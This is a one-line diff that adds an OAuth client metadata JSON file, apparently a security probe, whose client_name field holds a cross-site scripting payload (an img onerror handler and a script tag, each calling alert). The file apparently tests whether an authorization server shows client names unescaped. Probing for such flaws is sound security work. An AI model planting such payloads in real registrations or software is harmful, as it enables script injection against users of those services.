@@ -1,0 +1,1 @@
+{"client_id": "https://raw.githack.com/hxuu/gh-oidc-probe-8a3bde91cc/main/client_name_xss.json", "client_name": "\"><img src=x onerror=alert(1)><script>alert(2)</script>", "redirect_uris": ["https://example.com/callback"], "grant_types": ["authorization_code"], "response_types": ["code"], "token_endpoint_auth_method": "none"}
